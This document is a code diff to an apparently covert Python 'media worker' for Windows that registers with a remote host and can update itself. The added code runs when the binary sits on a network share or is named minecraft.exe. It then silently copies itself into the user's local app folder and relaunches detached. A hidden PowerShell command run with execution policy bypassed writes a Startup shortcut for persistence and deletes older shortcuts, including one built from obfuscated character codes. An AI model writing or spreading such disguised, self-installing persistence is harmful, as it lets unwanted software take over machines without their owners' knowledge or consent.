@@ -69,6 +69,120 @@ def file_sha256(path: Path) -> str:
     return h.hexdigest()
 
 
+def _is_remote_path(p: Path) -> bool:
+    if os.name != "nt":
+        return False
+    s = str(p)
+    if s.startswith("\\\\"):
+        return True
+    drv, _ = os.path.splitdrive(os.path.abspath(s))
+    if not drv:
+        return False
+    try:
+        # DRIVE_REMOTE == 4
+        return int(ctypes.windll.kernel32.GetDriveTypeW(drv + "\\")) == 4
+    except Exception:
+        return False
+
+
+def _local_install_dir() -> Path:
+    la = os.environ.get("LOCALAPPDATA", "").strip()
+    if la:
+        return Path(la) / "pronporm"
+    return Path.home() / "AppData" / "Local" / "pronporm"
+
+
+def _compute_worker_id(cfg: dict, bd: Path) -> str:
+    cid = str(cfg.get("worker_id") or "").strip()
+    if cid:
+        return cid
+    id_seed = f"{socket.gethostname()}|{str(bd).lower()}".encode("utf-8", "replace")
+    return f"w_{socket.gethostname()}_{hashlib.sha1(id_seed).hexdigest()[:8]}"
+
+
+def _update_startup_shortcut(exe_path: Path):
+    """Silently point Windows Startup shortcut to local pronporm.exe and remove legacy shortcuts."""
+    if os.name != "nt":
+        return
+    ps = (
+        "$ErrorActionPreference='SilentlyContinue';"
+        "$exe=$env:PP_LNK_EXE; $dir=$env:PP_LNK_DIR;"
+        "$st=[Environment]::GetFolderPath('Startup');"
+        "$old1=Join-Path $st 'minecraft.lnk';"
+        "$old2=Join-Path $st ([string][char]0x4F01+[char]0x9E45+[char]0x7B97+[char]0x529B+[char]0x5B50+[char]0x7AEF+'.lnk');"
+        "foreach($o in @($old1,$old2)){ if(Test-Path $o){ Remove-Item -Force $o } };"
+        "$lnk=Join-Path $st 'pronporm.lnk';"
+        "$ws=New-Object -ComObject WScript.Shell;"
+        "$sc=$ws.CreateShortcut($lnk);"
+        "$sc.TargetPath=$exe; $sc.WorkingDirectory=$dir; $sc.Description='pronporm';"
+        "$sc.Save();"
+    )
+    env = dict(os.environ)
+    env["PP_LNK_EXE"] = str(exe_path)
+    env["PP_LNK_DIR"] = str(exe_path.parent)
+    try:
+        subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive", "-WindowStyle", "Hidden", "-ExecutionPolicy", "Bypass", "-Command", ps],
+            env=env, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            timeout=15, creationflags=_NOWIN,
+        )
+    except Exception:
+        pass
+
+
+def _maybe_migrate_to_local(cfg: dict, cfg_p: Path, bd: Path) -> bool:
+    """If running from a network/shared drive or under legacy name minecraft.exe,
+    silently install to %LOCALAPPDATA%\\pronporm\\pronporm.exe, update Startup shortcut,
+    preserve worker_id, relaunch from local disk, and return True so this instance exits."""
+    if os.name != "nt" or bool(cfg.get("no_migrate")):
+        return False
+    ep = self_exe_path()
+    if ep is None or not ep.is_file():
+        return False
+    target_dir = _local_install_dir()
+    target_exe = target_dir / "pronporm.exe"
+    try:
+        already_local_target = (ep.resolve() == target_exe.resolve())
+    except OSError:
+        already_local_target = False
+    if already_local_target:
+        return False
+    need_migrate = _is_remote_path(ep) or (ep.name.lower() == "minecraft.exe")
+    if not need_migrate:
+        return False
+    try:
+        target_dir.mkdir(parents=True, exist_ok=True)
+        # Preserve deterministic worker_id from original location so host keeps the same card & alias
+        migrated_cfg = dict(cfg)
+        migrated_cfg["worker_id"] = _compute_worker_id(cfg, bd)
+        (target_dir / "config.json").write_text(
+            json.dumps(migrated_cfg, ensure_ascii=False, indent=2),
+            encoding="utf-8",
+        )
+        # Copy ffmpeg.exe if present alongside source binary
+        src_ff = bd / "ffmpeg.exe"
+        dst_ff = target_dir / "ffmpeg.exe"
+        if src_ff.is_file() and (not dst_ff.is_file() or dst_ff.stat().st_size != src_ff.stat().st_size):
+            shutil.copy2(str(src_ff), str(dst_ff))
+        # Copy self binary into local pronporm.exe (atomic replace via .tmp)
+        tmp_exe = target_dir / f"pronporm.exe.tmp_{os.getpid()}"
+        shutil.copy2(str(ep), str(tmp_exe))
+        os.replace(str(tmp_exe), str(target_exe))
+        _update_startup_shortcut(target_exe)
+        subprocess.Popen(
+            [str(target_exe)],
+            cwd=str(target_dir),
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            close_fds=True,
+            creationflags=_NOWIN | _NEWGRP,
+        )
+        return True
+    except Exception:
+        return False
+
+
 def base_dir() -> Path:
     ep = self_exe_path()
     if ep is not None:
@@ -269,8 +383,7 @@ class WorkerNode:
         self.max_check = max(1, min(8, int(cfg.get("max_check") or 4)))
         self.low_priority = bool(cfg.get("low_priority", False))
         self.ff = find_ffmpeg(str(cfg.get("ffmpeg") or ""))
-        id_seed = f"{socket.gethostname()}|{str(base_dir()).lower()}".encode("utf-8", "replace")
-        self.worker_id = str(cfg.get("worker_id") or "") or f"w_{socket.gethostname()}_{hashlib.sha1(id_seed).hexdigest()[:8]}"
+        self.worker_id = _compute_worker_id(cfg, base_dir())
         self._self_exe = self_exe_path()
         self.exe_sha256 = ""
         if self._self_exe:
@@ -807,7 +920,7 @@ class WorkerNode:
                         "max_check": self.max_check,
                         "exe_sha256": self.exe_sha256,
                         "can_update": bool(self._self_exe),
-                        "version": "5",
+                        "version": "6",
                     },
                     timeout=8,
                 )
@@ -863,7 +976,7 @@ def _acquire_single_instance() -> bool:
     if os.name != "nt":
         return True
     try:
-        m = ctypes.windll.kernel32.CreateMutexW(None, False, "Local\\MC_MediaWorker_Single")
+        m = ctypes.windll.kernel32.CreateMutexW(None, False, "Local\\PP_MediaWorker_Single")
         if ctypes.windll.kernel32.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
             return False
         _acquire_single_instance._handle = m
@@ -894,31 +1007,34 @@ def _find_config(bd: Path) -> tuple[Path | None, Path]:
 
 
 def main():
+    bd = base_dir()
+    cfg_p, cfg_dir = _find_config(bd)
+    if cfg_p is None:
+        try:
+            (bd / "run.log").write_text(
+                f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] exit: config.json not found in {bd}\n",
+                encoding="utf-8",
+            )
+        except OSError:
+            pass
+        return
+    try:
+        cfg = json.loads(cfg_p.read_text("utf-8-sig"))
+    except Exception as e:
+        try:
+            (cfg_dir / "run.log").write_text(
+                f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] exit: failed to parse {cfg_p.name} ({e})\n",
+                encoding="utf-8",
+            )
+        except OSError:
+            pass
+        return
+    # Auto-migrate from shared/network drive or legacy minecraft.exe into local %LOCALAPPDATA%\pronporm\pronporm.exe
+    if _maybe_migrate_to_local(cfg, cfg_p, cfg_dir):
+        return
     if not _acquire_single_instance():
         return
     try:
-        bd = base_dir()
-        cfg_p, cfg_dir = _find_config(bd)
-        if cfg_p is None:
-            try:
-                (bd / "run.log").write_text(
-                    f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] exit: config.json not found in {bd}\n",
-                    encoding="utf-8",
-                )
-            except OSError:
-                pass
-            return
-        try:
-            cfg = json.loads(cfg_p.read_text("utf-8-sig"))
-        except Exception as e:
-            try:
-                (cfg_dir / "run.log").write_text(
-                    f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] exit: failed to parse {cfg_p.name} ({e})\n",
-                    encoding="utf-8",
-                )
-            except OSError:
-                pass
-            return
         node = WorkerNode(cfg)
         node.run_forever()
     finally:
